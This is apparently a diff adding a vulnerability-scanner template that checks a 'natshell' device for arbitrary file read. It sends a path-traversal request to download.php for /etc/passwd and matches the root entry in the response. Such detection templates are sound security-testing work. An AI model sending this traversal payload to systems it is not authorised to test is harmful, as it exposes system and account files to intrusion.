@@ -1,0 +1,21 @@
+id: natshell-arbitrary-file-read
+info:
+  name: 'natshell-arbitrary-file-read'
+  author: xlens
+  severity: medium
+  reference:
+  - https://mp.weixin.qq.com/s/g4YNI6UBqIQcKL0TRkKWlw
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/download.php?file=../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: regex
+    part: body
+    regex:
+    - '(root|toor):[x*]:0:0:'
